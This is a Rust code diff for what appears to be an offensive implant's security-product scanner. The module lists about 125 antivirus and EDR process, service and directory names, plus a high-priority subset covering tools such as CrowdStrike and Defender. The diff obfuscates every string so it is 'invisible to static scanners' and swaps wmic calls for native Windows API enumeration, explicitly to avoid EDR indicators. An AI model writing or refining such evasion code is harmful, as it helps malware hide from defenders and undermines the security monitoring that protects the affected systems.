@@ -29,157 +29,160 @@
 use std::process::Command;
 use std::fs;
 use log::{info, warn, debug};
+use obfstr::obfstr;
 
-/// Known EDR/AV/Security product signatures
-/// 
-/// This list contains process names, service names, and directory names
-/// associated with various security products.
-const EDR_AV_SIGNATURES: [&str; 125] = [
-    "activeconsole", 
-    "ADA-PreCheck", 
-    "ahnlab", 
-    "amsi.dll", 
-    "anti malware", 
-    "anti-malware", 
-    "antimalware",
-    "anti virus",
-    "anti-virus",
-    "antivirus",
-    "appsense",
-    "attivo networks",
-    "attivonetworks",
-    "authtap",
-    "avast",
-    "avecto",
-    "bitdefender",
-    "blackberry",
-    "canary",
-    "carbonblack",
-    "carbon black",
-    "cb.exe",
-    "check point",
-    "ciscoamp",
-    "cisco amp",
-    "countercept",
-    "countertack",
-    "cramtray",
-    "crssvc",
-    "crowdstrike",
-    "csagent",
-    "csfalcon",
-    "csshell",
-    "cybereason",
-    "cyclorama",
-    "cylance",
-    "cynet",
-    "cyoptics",
-    "cyupdate",
-    "cyvera",
-    "cyserver",
-    "cytray",
-    "darktrace",
-    "deep instinct",
-    "defendpoint",
-    "defender",
-    "eectrl",
-    "elastic",
-    "endgame",
-    "f-secure",
-    "forcepoint",
-    "fortinet",
-    "fireeye",
-    "groundling",
-    "GRRservic",
-    "harfanglab",
-    "inspector",
-    "ivanti",
-    "juniper networks",
-    "kaspersky",
-    "lacuna",
-    "logrhythm",
-    "malware",
-    "malwarebytes",
-    "mandiant",
-    "mcafee",
-    "morphisec",
-    "msascuil",
-    "msmpeng",
-    "nissrv",
-    "omni",
-    "omniagent",
-    "osquery",
-    "Palo Alto Networks",
-    "pgeposervice",
-    "pgsystemtray",
-    "privilegeguard",
-    "procwall",
-    "protectorservic",
-    "qianxin",
-    "qradar",
-    "qualys",
-    "rapid7",
-    "redcloak",
-    "red canary",
-    "SanerNow",
-    "sangfor",
-    "secureworks",
-    "securityhealthservice",
-    "semlaunchsv",
-    "sentinel",
-    "sentinelone",
-    "sepliveupdat",
-    "sisidsservice",
-    "sisipsservice",
-    "sisipsutil",
-    "smc.exe",
-    "smcgui",
-    "snac64",
-    "somma",
-    "sophos",
-    "splunk",
-    "srtsp",
-    "symantec",
-    "symcorpu",
-    "symefasi",
-    "sysinternal",
-    "sysmon",
-    "tanium",
-    "tda.exe",
-    "tdawork",
-    "tehtris",
-    "threat",
-    "trellix",
-    "tpython",
-    "trend micro",
-    "uptycs",
-    "vectra",
-    "watchguard",
-    "wincollect",
-    "windowssensor",
-    "wireshark",
-    "withsecure",
-    "xagt.exe",
-    "xagtnotif.exe",
-];
+/// Returns EDR/AV/Security product signatures — runtime only via obfstr, invisible to static scanners
+fn edr_av_signatures() -> Vec<String> {
+    vec![
+        obfstr!("activeconsole").to_string(),
+        obfstr!("ADA-PreCheck").to_string(),
+        obfstr!("ahnlab").to_string(),
+        obfstr!("amsi.dll").to_string(),
+        obfstr!("anti malware").to_string(),
+        obfstr!("anti-malware").to_string(),
+        obfstr!("antimalware").to_string(),
+        obfstr!("anti virus").to_string(),
+        obfstr!("anti-virus").to_string(),
+        obfstr!("antivirus").to_string(),
+        obfstr!("appsense").to_string(),
+        obfstr!("attivo networks").to_string(),
+        obfstr!("attivonetworks").to_string(),
+        obfstr!("authtap").to_string(),
+        obfstr!("avast").to_string(),
+        obfstr!("avecto").to_string(),
+        obfstr!("bitdefender").to_string(),
+        obfstr!("blackberry").to_string(),
+        obfstr!("canary").to_string(),
+        obfstr!("carbonblack").to_string(),
+        obfstr!("carbon black").to_string(),
+        obfstr!("cb.exe").to_string(),
+        obfstr!("check point").to_string(),
+        obfstr!("ciscoamp").to_string(),
+        obfstr!("cisco amp").to_string(),
+        obfstr!("countercept").to_string(),
+        obfstr!("countertack").to_string(),
+        obfstr!("cramtray").to_string(),
+        obfstr!("crssvc").to_string(),
+        obfstr!("crowdstrike").to_string(),
+        obfstr!("csagent").to_string(),
+        obfstr!("csfalcon").to_string(),
+        obfstr!("csshell").to_string(),
+        obfstr!("cybereason").to_string(),
+        obfstr!("cyclorama").to_string(),
+        obfstr!("cylance").to_string(),
+        obfstr!("cynet").to_string(),
+        obfstr!("cyoptics").to_string(),
+        obfstr!("cyupdate").to_string(),
+        obfstr!("cyvera").to_string(),
+        obfstr!("cyserver").to_string(),
+        obfstr!("cytray").to_string(),
+        obfstr!("darktrace").to_string(),
+        obfstr!("deep instinct").to_string(),
+        obfstr!("defendpoint").to_string(),
+        obfstr!("defender").to_string(),
+        obfstr!("eectrl").to_string(),
+        obfstr!("elastic").to_string(),
+        obfstr!("endgame").to_string(),
+        obfstr!("f-secure").to_string(),
+        obfstr!("forcepoint").to_string(),
+        obfstr!("fortinet").to_string(),
+        obfstr!("fireeye").to_string(),
+        obfstr!("groundling").to_string(),
+        obfstr!("GRRservic").to_string(),
+        obfstr!("harfanglab").to_string(),
+        obfstr!("inspector").to_string(),
+        obfstr!("ivanti").to_string(),
+        obfstr!("juniper networks").to_string(),
+        obfstr!("kaspersky").to_string(),
+        obfstr!("lacuna").to_string(),
+        obfstr!("logrhythm").to_string(),
+        obfstr!("malware").to_string(),
+        obfstr!("malwarebytes").to_string(),
+        obfstr!("mandiant").to_string(),
+        obfstr!("mcafee").to_string(),
+        obfstr!("morphisec").to_string(),
+        obfstr!("msascuil").to_string(),
+        obfstr!("msmpeng").to_string(),
+        obfstr!("nissrv").to_string(),
+        obfstr!("omni").to_string(),
+        obfstr!("omniagent").to_string(),
+        obfstr!("osquery").to_string(),
+        obfstr!("Palo Alto Networks").to_string(),
+        obfstr!("pgeposervice").to_string(),
+        obfstr!("pgsystemtray").to_string(),
+        obfstr!("privilegeguard").to_string(),
+        obfstr!("procwall").to_string(),
+        obfstr!("protectorservic").to_string(),
+        obfstr!("qianxin").to_string(),
+        obfstr!("qradar").to_string(),
+        obfstr!("qualys").to_string(),
+        obfstr!("rapid7").to_string(),
+        obfstr!("redcloak").to_string(),
+        obfstr!("red canary").to_string(),
+        obfstr!("SanerNow").to_string(),
+        obfstr!("sangfor").to_string(),
+        obfstr!("secureworks").to_string(),
+        obfstr!("securityhealthservice").to_string(),
+        obfstr!("semlaunchsv").to_string(),
+        obfstr!("sentinel").to_string(),
+        obfstr!("sentinelone").to_string(),
+        obfstr!("sepliveupdat").to_string(),
+        obfstr!("sisidsservice").to_string(),
+        obfstr!("sisipsservice").to_string(),
+        obfstr!("sisipsutil").to_string(),
+        obfstr!("smc.exe").to_string(),
+        obfstr!("smcgui").to_string(),
+        obfstr!("snac64").to_string(),
+        obfstr!("somma").to_string(),
+        obfstr!("sophos").to_string(),
+        obfstr!("splunk").to_string(),
+        obfstr!("srtsp").to_string(),
+        obfstr!("symantec").to_string(),
+        obfstr!("symcorpu").to_string(),
+        obfstr!("symefasi").to_string(),
+        obfstr!("sysinternal").to_string(),
+        obfstr!("sysmon").to_string(),
+        obfstr!("tanium").to_string(),
+        obfstr!("tda.exe").to_string(),
+        obfstr!("tdawork").to_string(),
+        obfstr!("tehtris").to_string(),
+        obfstr!("threat").to_string(),
+        obfstr!("trellix").to_string(),
+        obfstr!("tpython").to_string(),
+        obfstr!("trend micro").to_string(),
+        obfstr!("uptycs").to_string(),
+        obfstr!("vectra").to_string(),
+        obfstr!("watchguard").to_string(),
+        obfstr!("wincollect").to_string(),
+        obfstr!("windowssensor").to_string(),
+        obfstr!("wireshark").to_string(),
+        obfstr!("withsecure").to_string(),
+        obfstr!("xagt.exe").to_string(),
+        obfstr!("xagtnotif.exe").to_string(),
+    ]
+}
 
-/// High-priority EDR products that require special handling
-const HIGH_PRIORITY_EDR: [&str; 15] = [
-    "crowdstrike",
-    "csfalcon",
-    "csagent",
-    "sentinelone",
-    "sentinel",
-    "carbonblack",
-    "cb.exe",
-    "cybereason",
-    "cylance",
-    "tanium",
-    "elastic",
-    "fireeye",
-    "mandiant",
-    "defender",
-    "msmpeng",
-];
+/// Returns high-priority EDR names — runtime only
+fn high_priority_edr() -> Vec<String> {
+    vec![
+        obfstr!("crowdstrike").to_string(),
+        obfstr!("csfalcon").to_string(),
+        obfstr!("csagent").to_string(),
+        obfstr!("sentinelone").to_string(),
+        obfstr!("sentinel").to_string(),
+        obfstr!("carbonblack").to_string(),
+        obfstr!("cb.exe").to_string(),
+        obfstr!("cybereason").to_string(),
+        obfstr!("cylance").to_string(),
+        obfstr!("tanium").to_string(),
+        obfstr!("elastic").to_string(),
+        obfstr!("fireeye").to_string(),
+        obfstr!("mandiant").to_string(),
+        obfstr!("defender").to_string(),
+        obfstr!("msmpeng").to_string(),
+    ]
+}
+
 
 /// Threat level based on detected security products
 #[derive(Debug, Clone, Copy, PartialEq, Eq, PartialOrd, Ord)]
@@ -258,11 +261,11 @@ impl ScanResults {
 }
 
 /// Check if a string matches any signature (case-insensitive)
-fn matches_signature(text: &str) -> Option<&'static str> {
+fn matches_signature(text: &str) -> Option<String> {
     let text_lower = text.to_lowercase();
-    for sig in EDR_AV_SIGNATURES.iter() {
+    for sig in edr_av_signatures().iter() {
         if text_lower.contains(&sig.to_lowercase()) {
-            return Some(sig);
+            return Some(sig.clone());
         }
     }
     None
@@ -271,43 +274,97 @@ fn matches_signature(text: &str) -> Option<&'static str> {
 /// Check if detected product is high priority
 fn is_high_priority(name: &str) -> bool {
     let name_lower = name.to_lowercase();
-    HIGH_PRIORITY_EDR.iter().any(|&hp| name_lower.contains(&hp.to_lowercase()))
+    high_priority_edr().iter().any(|hp| name_lower.contains(&hp.to_lowercase()))
 }
 
-/// Get running processes using WMIC
+/// Get running processes — Toolhelp32 API, ZERO child process spawning.
+/// WMIC removed: wmic.exe spawn is a tier-1 EDR IOC.
 fn get_running_processes() -> Vec<String> {
-    let output = Command::new("wmic")
-        .args(&["process", "get", "name"])
-        .output();
-    
-    match output {
-        Ok(out) => {
-            String::from_utf8_lossy(&out.stdout)
-                .lines()
-                .map(|s| s.trim().to_string())
-                .filter(|s| !s.is_empty() && s != "Name")
-                .collect()
+    use winapi::um::tlhelp32::{
+        CreateToolhelp32Snapshot, Process32FirstW, Process32NextW,
+        PROCESSENTRY32W, TH32CS_SNAPPROCESS,
+    };
+    use winapi::um::handleapi::{CloseHandle, INVALID_HANDLE_VALUE};
+    use winapi::shared::minwindef::FALSE;
+
+    let mut results = Vec::new();
+    unsafe {
+        let snapshot = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+        if snapshot == INVALID_HANDLE_VALUE { return results; }
+        let mut entry: PROCESSENTRY32W = std::mem::zeroed();
+        entry.dwSize = std::mem::size_of::<PROCESSENTRY32W>() as u32;
+        if Process32FirstW(snapshot, &mut entry) != FALSE {
+            loop {
+                let len = entry.szExeFile.iter().position(|&c| c == 0).unwrap_or(260);
+                let name = String::from_utf16_lossy(&entry.szExeFile[..len]);
+                if !name.is_empty() { results.push(name); }
+                if Process32NextW(snapshot, &mut entry) == FALSE { break; }
+            }
         }
-        Err(_) => Vec::new()
+        CloseHandle(snapshot);
     }
+    results
 }
 
-/// Get running services using WMIC
+/// Get running services — SCM EnumServicesStatusExW, ZERO process spawning.
 fn get_running_services() -> Vec<String> {
-    let output = Command::new("wmic")
-        .args(&["service", "get", "name"])
-        .output();
-    
-    match output {
-        Ok(out) => {
-            String::from_utf8_lossy(&out.stdout)
-                .lines()
-                .map(|s| s.trim().to_string())
-                .filter(|s| !s.is_empty() && s != "Name")
-                .collect()
+    use winapi::um::winsvc::{
+        OpenSCManagerW, EnumServicesStatusExW, CloseServiceHandle,
+        ENUM_SERVICE_STATUS_PROCESSW,
+    };
+    use winapi::shared::minwindef::FALSE;
+
+    // Raw constants not all exported by winapi 0.3
+    const SC_MANAGER_ENUMERATE_SERVICE: u32 = 0x0004;
+    const SERVICE_WIN32: u32 = 0x00000030;
+    const SERVICE_ACTIVE: u32 = 0x00000001;
+    const SC_ENUM_PROCESS_INFO: u32 = 0;
+
+    let mut results = Vec::new();
+    unsafe {
+        let scm = OpenSCManagerW(
+            std::ptr::null(), std::ptr::null(),
+            SC_MANAGER_ENUMERATE_SERVICE,
+        );
+        if scm.is_null() { return results; }
+
+        let mut needed: u32 = 0;
+        let mut returned: u32 = 0;
+        let mut resume: u32 = 0;
+
+        // First call — get buffer size
+        EnumServicesStatusExW(
+            scm, SC_ENUM_PROCESS_INFO, SERVICE_WIN32, SERVICE_ACTIVE,
+            std::ptr::null_mut(), 0, &mut needed, &mut returned,
+            &mut resume, std::ptr::null(),
+        );
+
+        if needed > 0 {
+            let mut buf: Vec<u8> = vec![0u8; needed as usize];
+            resume = 0;
+            let ok = EnumServicesStatusExW(
+                scm, SC_ENUM_PROCESS_INFO, SERVICE_WIN32, SERVICE_ACTIVE,
+                buf.as_mut_ptr(), needed, &mut needed, &mut returned,
+                &mut resume, std::ptr::null(),
+            );
+            if ok != FALSE {
+                let stride = std::mem::size_of::<ENUM_SERVICE_STATUS_PROCESSW>();
+                for i in 0..returned as usize {
+                    let e = &*(buf.as_ptr().add(i * stride)
+                        as *const ENUM_SERVICE_STATUS_PROCESSW);
+                    if !e.lpServiceName.is_null() {
+                        let ptr = e.lpServiceName;
+                        let len = (0usize..).find(|&j| *ptr.add(j) == 0).unwrap_or(0);
+                        let name = String::from_utf16_lossy(
+                            std::slice::from_raw_parts(ptr, len));
+                        if !name.is_empty() { results.push(name); }
+                    }
+                }
+            }
         }
-        Err(_) => Vec::new()
+        CloseServiceHandle(scm);
     }
+    results
 }
 
 /// Scan directories for security products
@@ -348,7 +405,7 @@ pub fn scan_for_security_products() -> ScanResults {
     debug!("[EDR] Checking running processes...");
     for proc in get_running_processes() {
         if let Some(sig) = matches_signature(&proc) {
-            let is_hp = is_high_priority(sig);
+            let is_hp = is_high_priority(sig.as_str());
             if is_hp {
                 high_priority_count += 1;
             }
@@ -367,7 +424,7 @@ pub fn scan_for_security_products() -> ScanResults {
         if let Some(sig) = matches_signature(&svc) {
             // Avoid duplicates
             if !detected.iter().any(|d| d.name.to_lowercase() == svc.to_lowercase()) {
-                let is_hp = is_high_priority(sig);
+                let is_hp = is_high_priority(sig.as_str());
                 if is_hp {
                     high_priority_count += 1;
                 }
